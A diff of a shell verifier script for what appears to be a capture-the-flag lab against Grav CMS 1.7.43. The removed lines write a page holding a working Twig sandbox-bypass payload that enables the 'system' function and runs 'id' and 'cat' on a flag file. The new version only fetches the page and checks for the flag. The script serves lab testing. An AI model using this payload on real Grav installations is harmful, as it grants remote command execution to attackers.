@@ -1,31 +1,16 @@
 #!/bin/sh
 set -eu
 : "${EXPECTED_WEB_FLAG:?EXPECTED_WEB_FLAG is required}"
-page=/var/www/html/racers/user/pages/99.race-ci-rce
-mkdir -p "$page"
-cat > "$page/default.md" <<'EOF'
----
-title: Race CI RCE Validation
-process:
-  twig: true
----
 
-{% set arr = {'1':'system', '2':'foo'} %}
-{{ var_dump(grav.twig.twig_vars['config'].set('system.twig.safe_functions', arr)) }}
-{{ system('id') }}
-{{ system('cat /var/lib/race/web.txt') }}
-EOF
-chown -R www-data:www-data "$page"
-trap 'rm -rf "$page"' EXIT
-body=$(curl -fsS "http://127.0.0.1/racers/race-ci-rce")
+# The exploit page must already have been created and saved by Patrick through
+# the real Grav Admin editor in admin-ui.py. This script is only an independent
+# player-side HTTP verifier; it must never write into the target filesystem.
+
+body=$(curl -fsS "http://127.0.0.1/racers/race-ci-twig-ui")
 printf '%s' "$body" | grep -q 'uid=33(www-data)'
 if ! printf '%s' "$body" | grep -Fq "$EXPECTED_WEB_FLAG"; then
-    echo "DEBUG: Twig response did not contain the Web Flag"
+    echo "FAIL: Admin-created Twig page did not return the exact Web Flag"
     printf '%s\n' "$body" | tail -n 30
-    echo "DEBUG: Web Flag file as www-data:"
-    /usr/bin/sudo -u www-data /bin/cat /var/lib/race/web.txt || true
-    echo "DEBUG: Web Flag file metadata:"
-    stat -c '%U:%G:%a %n' /var/lib/race/web.txt || true
     exit 1
 fi
-echo "PASS: Grav 1.7.43 Twig sandbox bypass executed as www-data and returned the Web Flag"
+echo "PASS: Patrick's Admin-created Twig sandbox bypass executed as www-data and returned the exact Web Flag"
